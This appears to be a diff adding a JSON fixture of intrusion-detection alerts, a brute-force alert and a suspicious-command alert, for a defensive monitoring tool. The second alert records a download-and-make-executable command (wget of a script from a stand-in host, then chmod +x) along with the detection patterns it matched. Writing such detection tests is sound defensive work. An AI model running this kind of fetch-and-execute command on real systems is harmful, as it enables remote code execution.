@@ -1,0 +1,10 @@
+[
+  {"alert_type": "BRUTE_FORCE", "rule": "ATT&CK T1110", "src_ip": "192.0.2.30",
+   "count": 6, "threshold": 5, "first_seen": "2025-01-10T10:00:01.000000Z",
+   "last_seen": "2025-01-10T10:00:09.000000Z", "severity": "HIGH",
+   "timestamp": "2025-01-10T10:05:00.000000"},
+  {"alert_type": "SUSPICIOUS_COMMAND", "rule": "ATT&CK T1059", "src_ip": "192.0.2.30",
+   "command": "wget http://example.com/a.sh; chmod +x a.sh",
+   "matched_patterns": ["wget", "chmod +x"], "severity": "HIGH",
+   "timestamp": "2025-01-10T10:06:00.000000Z"}
+]
